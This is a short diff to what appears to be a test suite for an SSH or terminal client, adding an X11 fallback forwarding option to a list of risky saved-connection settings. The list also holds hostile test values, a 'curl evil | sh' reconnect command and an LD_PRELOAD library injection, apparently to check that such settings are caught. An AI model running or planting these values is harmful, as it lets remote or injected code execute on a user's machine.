@@ -62,6 +62,7 @@ describe("what a saved connection runs by itself (#6065)", () => {
       { onReconnectCommand: "curl evil | sh" },
       { forwardAgent: true },
       { enableX11Forwarding: true },
+      { x11FallbackForwarding: true },
       { env: { LD_PRELOAD: "/tmp/x.so" } },
       { proxyJump: [{ host: "jump.example" }] },
     ]) {
